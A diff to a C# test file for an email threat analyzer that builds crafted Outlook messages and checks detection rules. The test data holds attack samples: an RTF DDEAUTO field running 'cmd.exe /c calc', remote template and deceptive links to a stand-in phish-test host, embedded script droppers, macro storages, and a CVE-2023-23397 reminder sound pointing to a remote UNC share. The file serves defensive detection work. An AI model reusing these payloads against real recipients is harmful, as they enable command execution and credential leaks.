@@ -72,8 +72,17 @@ public sealed class OutlookMessageTests
 
         byte[] packed = [0, 0, 0, 0, 2, 0, .. "run.ps1\0C:\\a\0"u8, 0, 0, 3, 0, 1, 0, 0, 0, 0, .. BitConverter.GetBytes(Dropper.Length), .. Encoding.ASCII.GetBytes(Dropper)];
         var program = Analyzer.Analyze("a.msg", Write(Mail(new Node("__substg1.0_3701000D", Children: [new("\u0001Ole10Native", packed)]))));
-        Assert.Equal("run.ps1", Assert.Single(program.Attachments!).FileName);
+        Assert.Equal(["a.msg", "embedded object", "run.ps1"], program.WithAttachments().Select(a => a.FileName));
         Assert.NotEqual(ThreatVerdict.Benign, program.Verdict);
+
+        // An empty stream or other content does not change where it leads
+        Assert.All([[], Encoding.ASCII.GetBytes("Nothing to see")], (byte[] content) => Assert.All(["https://files.phish-test.sbs/invoice", @"\\files.phish-test.sbs\share\a.js"], path =>
+        {
+            var reference = Analyzer.Analyze("a.msg", Write(Mail(Text("3707", "Invoice.pdf"), Text("370D", path), new Node("__substg1.0_37010102", content))));
+            Assert.Contains(reference.Findings, f => f.Contains("Invoice.pdf") && AnalysisGap.IsIn(f));
+        }));
+        byte[] stored = [.. new byte[8], 3, 0, 5, 0x37, 6, 0, 0, 0, 1, 0, 0, 0, 0, 0, 0, 0];
+        Assert.Equal(ThreatVerdict.Benign, Analyzer.Analyze("a.msg", Write(Mail(Text("3707", "a.txt"), Text("370D", "https://intranet.contoso.com/a.txt"), new Node("__substg1.0_37010102", "Hello"u8.ToArray()), new Node("__properties_version1.0", stored)))).Verdict);
 
         Assert.Equal(ThreatVerdict.Unknown, Analyzer.Analyze("a.msg", Write(Mail(new Node("__substg1.0_3701000D", Children: [new("Something", [1])])))).Verdict);
     }
@@ -93,12 +102,73 @@ public sealed class OutlookMessageTests
         byte[] packed = [0, 0, 0, 0, 2, 0, .. "run.js\0C:\\a\0"u8, 0, 0, 3, 0, 1, 0, 0, 0, 0, .. BitConverter.GetBytes(Dropper.Length), .. Encoding.ASCII.GetBytes(Dropper)];
         var both = Analyzer.Analyze("a.msg", Write([Text("001A", "IPM.Note"), Text("1000", "Hello"), new("__ATTACH_version1.0_#00000000", Children:
             [Text("3707", "note.txt"), new("__substg1.0_37010102", [65]), new("__substg1.0_3701000D", Children: [new("\u0001Ole10Native", packed)])])]));
-        Assert.Equal(["note.txt", "run.js"], both.Attachments!.Select(a => a.FileName).Order(StringComparer.Ordinal));
+        Assert.Equal(["note.txt", "note.txt", "run.js"], both.WithAttachments().Skip(1).Select(a => a.FileName).Order(StringComparer.Ordinal));
+
+        // A picture does not say anything about what else is in the object
+        Node[] macros = [new("WordDocument", new byte[5000]), new("Macros", Children: [new("VBA", Children: [new("_VBA_PROJECT", new byte[50])])])];
+        Assert.All([[], [new("CONTENTS", Picture)], [new("\u0001Ole10Native", [0, 0, 0, 0, 2, 0, .. "a.txt\0a\0"u8, 0, 0, 3, 0, 1, 0, 0, 0, 0, 1, 0, 0, 0, 65])]], (Node[] decoy) =>
+        {
+            var word = Analyzer.Analyze("a.msg", Write([Text("001A", "IPM.Note"), Text("1000", "Hello"), new("__attach_version1.0_#00000000", Children: [new("__substg1.0_3701000D", Children: [.. macros, .. decoy])])]));
+            Assert.Contains(Assert.Single(word.Attachments!).MatchedRules, r => r.RuleId == "NL-YARA-014");
+        });
 
         // An empty file and a picture from the clipboard are nothing unusual
         var text = Text("1000", string.Concat(Enumerable.Repeat("Our garden opens in March. ", 80)));
         Assert.Equal(ThreatVerdict.Benign, Analyzer.Analyze("a.msg", Write([Text("001A", "IPM.Note"), text, new("__attach_version1.0_#00000000", Children: [Text("3707", "a.txt"), new("__substg1.0_37010102", [])]),
-            new("__attach_version1.0_#00000001", Children: [new("__substg1.0_3701000D", Children: [new("CONTENTS", [40, 0, 0, 0, .. new byte[100]])])])])).Verdict);
+            new("__attach_version1.0_#00000001", Children: [new("__substg1.0_3701000D", Children: [new("CONTENTS", Picture), new("\u0003ObjInfo", [0, 0])])])])).Verdict);
+    }
+
+    /// <summary>The text of a message without HTML is a document that Word shows, with everything a document can do.</summary>
+    [Theory]
+    [InlineData(@"{\field{\*\fldinst DDEAUTO cmd.exe ""/c calc""}{\fldrslt x}}", "NL-YARA-020")]
+    [InlineData(@"{\*\template https://collect.phish-test.sbs/t.dotm}", "NL-YARA-016")]
+    [InlineData(@"{\field{\*\fldinst HYPERLINK ""https://collect.phish-test.sbs/a""}{\fldrslt https://login.microsoftonline.com/}}", "NL-MAIL-003")]
+    [InlineData(@"{\field{\*\fldinst HYPERLINK ""https://collect.phish-test.sbs/a""}{\fldrslt https://login.microsoftonline.com/}}\fromhtml0", "NL-MAIL-003")]
+    [InlineData(@"{\field{\*\fldinst HYPERLINK ""https://collect.phish-test.sbs/a""}{\fldrslt https://login.microsoftonline.com/}}{\*\htmltag}\fromhtml1", "NL-MAIL-003")]
+    public void RichTextOfAMessage_IsReadLikeADocument(string body, string rule)
+    {
+        Node[] Mail(params Node[] more) => [Text("001A", "IPM.Note"), Text("0037", "Hello"), new("__substg1.0_10090102", Compress($@"{{\rtf1\ansi Dear Ana, {body}}}")), .. more];
+
+        // The same address in another body is no reason to leave it out here
+        Assert.All([Mail(), Mail(Text("1000", "Dear Ana")), Mail(Text("1013", "<p>Dear Ana <a href='https://collect.phish-test.sbs/a'>read more</a>"))], mail =>
+            Assert.Contains(Analyzer.Analyze("a.msg", Write(mail)).MatchedRules, r => r.RuleId == rule));
+    }
+
+    [Fact]
+    public void RichTextOfAMessage_ReportsWhatIsHiddenOrMissing()
+    {
+        static StaticArtifactAnalysisResult With(string body) => Analyzer.Analyze("a.msg", Write([Text("001A", "IPM.Note"), Text("1000", "Hello"), new("__substg1.0_10090102", Compress($@"{{\rtf1\ansi {body}}}"))]));
+
+        Assert.Equal(ThreatVerdict.Unknown, With(@"{\object{\*\objdata 0105000002}}").Verdict);
+        Assert.Contains(With(@"{\object{\*\objdata 01{\*\x 02}05}}").Findings, f => f.Contains("interrupted by commands"));
+        Assert.Contains(With(@"{\field{\*\fldinst INCLUDEPICTURE ""https://collect.phish-test.sbs/p.png"" \\d}}").CarvedIocs, i => i.Value == "https://collect.phish-test.sbs/p.png");
+    }
+
+    /// <summary>A long address next to thousands of links must not be stored once for each of them.</summary>
+    [Fact]
+    public void ManyLinksInAMessage_TakeLittleMemory()
+    {
+        var rich = $@"{{\rtf1 {string.Concat(Enumerable.Repeat($@"{{\field{{\*\fldinst HYPERLINK ""https://a.example/{new string('a', 30_000)}""}}{string.Concat(Enumerable.Repeat(@"{\fldrslt a}", 1900))}}}", 1))}}}";
+        var message = Write([Text("001A", "IPM.Note"), new("__substg1.0_10090102", Compress(rich))]);
+        var before = GC.GetAllocatedBytesForCurrentThread();
+
+        Analyzer.Analyze("a.msg", message);
+
+        Assert.InRange(GC.GetAllocatedBytesForCurrentThread() - before, 0, 100_000_000);
+    }
+
+    /// <summary>CVE-2023-23397. The number of the property is only known from a list in the message.</summary>
+    [Fact]
+    public void SoundOfAReminder_IsFound()
+    {
+        const string server = @"\\files.phish-test.sbs\share\a.wav";
+        static StaticArtifactAnalysisResult With(string property, string value, bool isListed) => Analyzer.Analyze("a.msg", Write([Text("001A", "IPM.Appointment"), Text("1000", "Our garden opens in March."), Text(property, value),
+            .. isListed ? [new Node("__nameid_version1.0", Children: [new("__substg1.0_00030102", [0x01, 0x85, 0, 0, 6, 0, 0, 0, 0x1F, 0x85, 0, 0, 6, 0, 2, 0])])] : Array.Empty<Node>()]));
+
+        Assert.Contains(With("8002", server, isListed: true).MatchedRules, r => r.RuleId == "NL-MAIL-008" && r.MatchedIndicators.Contains(server));
+        Assert.Contains(With("8001", server, isListed: false).MatchedRules, r => r.RuleId == "NL-MAIL-008");
+        Assert.Equal(ThreatVerdict.Benign, With("8002", "reminder.wav", isListed: true).Verdict);
+        Assert.Equal(ThreatVerdict.Benign, With("8003", server, isListed: true).Verdict);
     }
 
     [Fact]
@@ -145,6 +215,9 @@ public sealed class OutlookMessageTests
 
         Assert.True(clock.Elapsed < TimeSpan.FromSeconds(10), $"took {clock.Elapsed}");
     }
+
+    /// <summary>A picture from the clipboard, 4 by 4 pixels.</summary>
+    private static readonly byte[] Picture = [40, 0, 0, 0, 4, 0, 0, 0, 4, 0, 0, 0, 1, 0, 24, 0, .. new byte[72]];
 
     private static Node Text(string property, string value) => new($"__substg1.0_{property}001F", Encoding.Unicode.GetBytes(value));
 
